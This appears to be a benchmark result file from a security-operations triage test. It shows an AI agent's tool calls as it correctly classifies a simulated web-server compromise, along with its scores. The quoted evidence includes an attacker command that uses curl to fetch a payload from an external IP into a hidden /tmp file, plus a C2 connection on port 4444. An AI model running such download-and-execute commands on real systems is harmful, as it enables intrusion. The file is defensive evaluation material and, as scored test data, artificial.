@@ -1,0 +1,214 @@
+{
+  "suite_version": "2026.12.v1",
+  "cache_key": "51bd5dbfa819781d",
+  "timestamp_utc": "2026-12-28T11:46:34.350223+00:00",
+  "model_id": "workers-ai/@cf/qwen/qwen3.8-27b",
+  "model_slug": "cf-qwen-3.8-27b",
+  "model_display_name": "Qwen 3.8 27B",
+  "provider": "workers-ai",
+  "track": "case_shadow",
+  "scenario_id": "ta0002_tp_webserver_lotl_script_exec",
+  "tactic_id": "TA0002",
+  "tactic_name": "Execution",
+  "ground_truth_label": "true_positive",
+  "status": "ok",
+  "error": null,
+  "raw_decision": {
+    "disposition": "true_positive",
+    "confidence": 0.97,
+    "recommended_severity": "critical",
+    "tactic_id": "TA0002",
+    "technique_ids": [
+      "T1059.004",
+      "T1105",
+      "T1071.001",
+      "T1036.005"
+    ],
+    "cited_evidence_ids": [
+      "ev_ta0002_tp_002",
+      "ev_ta0002_tp_003",
+      "ev_ta0002_tp_004",
+      "ev_ta0002_tp_005"
+    ],
+    "key_evidence": [
+      "Java web worker spawned /bin/sh -c curl -sS http://198.51.100.120/stage.bin -o /tmp/.cache_upd under www-data (ev_ta0002_tp_002)",
+      "Hidden unsigned executable /tmp/.cache_upd created in /tmp by www-data via curl (ev_ta0002_tp_003)",
+      "Unsigned binary /tmp/.cache_upd --daemon executed from /tmp under www-data (ev_ta0002_tp_004)",
+      "Outbound TCP C2 connection from 10.10.3.7 to 198.51.100.120:4444 (ev_ta0002_tp_005)",
+      "EDR confirms: binary_signed=false, tmp_execution=true, change_ticket=null, host_role=internet_facing_prod_web",
+      "Baseline z-score 7.28 with 0% prevalence - completely novel behavior for prod-web-tier peer group"
+    ],
+    "recommended_action": "Immediately contain app-web-07 via CrowdStrike to isolate the compromised host, then perform forensic imaging and memory capture before remediation. Block 198.51.100.120 at the perimeter and hunt for other hosts communicating with this C2 IP.",
+    "rationale": "This is a confirmed remote code execution (RCE) compromise with a complete attack chain: (1) Java web worker on internet-facing production host app-web-07 spawned a shell to download a payload from external IP 198.51.100.120, (2) the unsigned binary was written to /tmp/.cache_upd (masquerading as a cache file), (3) it was executed with --daemon flag, and (4) a C2 connection was established to 198.51.100.120:4444 (classic Metasploit default port). No benign explanation exists: there is no change ticket, the behavior is 7.28 sigma above baseline with zero peer prevalence, the binary is unsigned, executed from /tmp, and the host is internet-facing production. The www-data user context confirms exploitation of the web application rather than authorized administrative activity."
+  },
+  "scores": {
+    "overall": 1.0,
+    "decision_correct": true,
+    "decision_score": 1.0,
+    "false_positive": false,
+    "false_negative": false,
+    "evidence_grounding": 1.0,
+    "hallucinated_citations": 0,
+    "cited_valid_ids": [
+      "ev_ta0002_tp_002",
+      "ev_ta0002_tp_003",
+      "ev_ta0002_tp_004",
+      "ev_ta0002_tp_005"
+    ],
+    "cited_invalid_ids": [],
+    "mitre_accuracy": 1.0,
+    "query_validity": 1.0,
+    "brier_score": 0.0009,
+    "soar_safety": 1.0,
+    "soar_violation": false,
+    "tool_calls_total": 10,
+    "notes": []
+  },
+  "usage": {
+    "prompt_tokens": 22770,
+    "completion_tokens": 3358,
+    "cached_tokens": 0,
+    "neurons": 1908.3726654052734,
+    "cost_usd": 0.0209921,
+    "api_calls": 4,
+    "latency_ms": 79121.73
+  },
+  "trace": [
+    {
+      "turn": 1,
+      "tool_name": "get_edr_context",
+      "arguments": {},
+      "ok": true,
+      "row_count": null,
+      "output_preview": "{\"binary_signed\": false, \"tmp_execution\": true, \"change_ticket\": null, \"host_role\": \"internet_facing_prod_web\"}"
+    },
+    {
+      "turn": 1,
+      "tool_name": "get_entity_history",
+      "arguments": {
+        "entity_value": "app-web-07"
+      },
+      "ok": true,
+      "row_count": 8,
+      "output_preview": "{\"entity\": \"app-web-07\", \"event_count\": 8, \"first_seen\": \"2026-12-27T14:04:12Z\", \"last_seen\": \"2026-12-27T14:25:12Z\", \"log_sources\": [\"crowdstrike_edr\", \"linux_auditd\"], \"event_ids\": [\"ev_ta0002_tp_002\", \"ev_ta0002_tp_003\", \"ev_ta0002_tp_00"
+    },
+    {
+      "turn": 1,
+      "tool_name": "search_events",
+      "arguments": {
+        "query": "device.hostname=\"app-web-07\" class_uid=1007",
+        "limit": 50
+      },
+      "ok": true,
+      "row_count": 5,
+      "output_preview": "{\"ok\": true, \"rows\": [{\"id\": \"ev_ta0002_tp_002\", \"time\": \"2026-12-27T14:04:12Z\", \"timestamp\": \"2026-12-27T14:04:12Z\", \"class_uid\": 1007, \"category_uid\": 1, \"activity_id\": 1, \"status_id\": 1, \"severity_id\": 5, \"metadata_log_source\": \"crowdstr"
+    },
+    {
+      "turn": 2,
+      "tool_name": "search_events",
+      "arguments": {
+        "limit": 25,
+        "query": "device.hostname=\"app-web-07\" class_uid=4001"
+      },
+      "ok": true,
+      "row_count": 1,
+      "output_preview": "{\"ok\": true, \"rows\": [{\"id\": \"ev_ta0002_tp_005\", \"time\": \"2026-12-27T14:04:18Z\", \"timestamp\": \"2026-12-27T14:04:18Z\", \"class_uid\": 4001, \"category_uid\": 4, \"activity_id\": 1, \"status_id\": 1, \"severity_id\": 4, \"metadata_log_source\": \"crowdstr"
+    },
+    {
+      "turn": 2,
+      "tool_name": "search_events",
+      "arguments": {
+        "limit": 25,
+        "query": "device.hostname=\"app-web-07\" class_uid=1001"
+      },
+      "ok": true,
+      "row_count": 2,
+      "output_preview": "{\"ok\": true, \"rows\": [{\"id\": \"ev_ta0002_tp_003\", \"time\": \"2026-12-27T14:04:14Z\", \"timestamp\": \"2026-12-27T14:04:14Z\", \"class_uid\": 1001, \"category_uid\": 1, \"activity_id\": 1, \"status_id\": 1, \"severity_id\": 4, \"metadata_log_source\": \"linux_au"
+    },
+    {
+      "turn": 2,
+      "tool_name": "search_events",
+      "arguments": {
+        "limit": 25,
+        "query": "device.hostname=\"app-web-07\" class_uid=2004"
+      },
+      "ok": true,
+      "row_count": 0,
+      "output_preview": "{\"ok\": true, \"rows\": [], \"total_matched\": 0, \"error\": null, \"executed_sql\": \"SELECT * FROM (SELECT * FROM ocsf_events WHERE ((\\\"device_hostname\\\" IS NOT NULL AND LOWER(CAST(\\\"device_hostname\\\" AS VARCHAR)) = LOWER(?)) AND (\\\"class_uid\\\" IS "
+    },
+    {
+      "turn": 3,
+      "tool_name": "propose_soar_action",
+      "arguments": {
+        "action": "crowdstrike.contain_host",
+        "target": "app-web-07",
+        "rationale": "Confirmed RCE attack chain: java web worker spawned shell, downloaded unsigned payload from 198.51.100.120 to /tmp/.cache_upd, executed it with --daemon flag, and established C2 connection to 198.51.100.120:4444. Host is internet-facing production web server with active compromise. Immediate containment required to prevent lateral movement and data exfiltration.",
+        "requires_approval": true
+      },
+      "ok": true,
+      "row_count": null,
+      "output_preview": "{\"ok\": true, \"status\": \"queued_for_review\", \"action\": \"crowdstrike.contain_host\", \"target\": \"app-web-07\", \"requires_approval\": true}"
+    },
+    {
+      "turn": 3,
+      "tool_name": "propose_soar_action",
+      "arguments": {
+        "action": "akamai.block_ip",
+        "target": "198.51.100.120",
+        "rationale": "External IP 198.51.100.120 is the C2 server used to deliver the malicious payload (stage.bin) and maintain command-and-control on port 4444. Blocking at the edge prevents further communication with the compromised host and protects other assets from the same threat actor.",
+        "requires_approval": true
+      },
+      "ok": true,
+      "row_count": null,
+      "output_preview": "{\"ok\": true, \"status\": \"queued_for_review\", \"action\": \"akamai.block_ip\", \"target\": \"198.51.100.120\", \"requires_approval\": true}"
+    },
+    {
+      "turn": 3,
+      "tool_name": "propose_soar_action",
+      "arguments": {
+        "action": "case.add_tag",
+        "target": "active-compromise-rce",
+        "rationale": "Tagging case with active-compromise-rce to flag for incident response team and enable correlation with other cases involving the same C2 IP or payload.",
+        "requires_approval": false
+      },
+      "ok": true,
+      "row_count": null,
+      "output_preview": "{\"ok\": true, \"status\": \"queued_for_review\", \"action\": \"case.add_tag\", \"target\": \"active-compromise-rce\", \"requires_approval\": false}"
+    },
+    {
+      "turn": 4,
+      "tool_name": "submit_case_verdict",
+      "arguments": {
+        "disposition": "true_positive",
+        "confidence": 0.97,
+        "recommended_severity": "critical",
+        "tactic_id": "TA0002",
+        "technique_ids": [
+          "T1059.004",
+          "T1105",
+          "T1071.001",
+          "T1036.005"
+        ],
+        "cited_evidence_ids": [
+          "ev_ta0002_tp_002",
+          "ev_ta0002_tp_003",
+          "ev_ta0002_tp_004",
+          "ev_ta0002_tp_005"
+        ],
+        "key_evidence": [
+          "Java web worker spawned /bin/sh -c curl -sS http://198.51.100.120/stage.bin -o /tmp/.cache_upd under www-data (ev_ta0002_tp_002)",
+          "Hidden unsigned executable /tmp/.cache_upd created in /tmp by www-data via curl (ev_ta0002_tp_003)",
+          "Unsigned binary /tmp/.cache_upd --daemon executed from /tmp under www-data (ev_ta0002_tp_004)",
+          "Outbound TCP C2 connection from 10.10.3.7 to 198.51.100.120:4444 (ev_ta0002_tp_005)",
+          "EDR confirms: binary_signed=false, tmp_execution=true, change_ticket=null, host_role=internet_facing_prod_web",
+          "Baseline z-score 7.28 with 0% prevalence - completely novel behavior for prod-web-tier peer group"
+        ],
+        "recommended_action": "Immediately contain app-web-07 via CrowdStrike to isolate the compromised host, then perform forensic imaging and memory capture before remediation. Block 198.51.100.120 at the perimeter and hunt for other hosts communicating with this C2 IP.",
+        "rationale": "This is a confirmed remote code execution (RCE) compromise with a complete attack chain: (1) Java web worker on internet-facing production host app-web-07 spawned a shell to download a payload from external IP 198.51.100.120, (2) the unsigned binary was written to /tmp/.cache_upd (masquerading as a cache file), (3) it was executed with --daemon flag, and (4) a C2 connection was established to 198.51.100.120:4444 (classic Metasploit default port). No benign explanation exists: there is no change ticket, the behavior is 7.28 sigma above baseline with zero peer prevalence, the binary is unsigned, executed from /tmp, and the host is internet-facing production. The www-data user context confirms exploitation of the web application rather than authorized administrative activity."
+      },
+      "ok": true,
+      "row_count": null,
+      "output_preview": "Terminal verdict submitted."
+    }
+  ]
+}
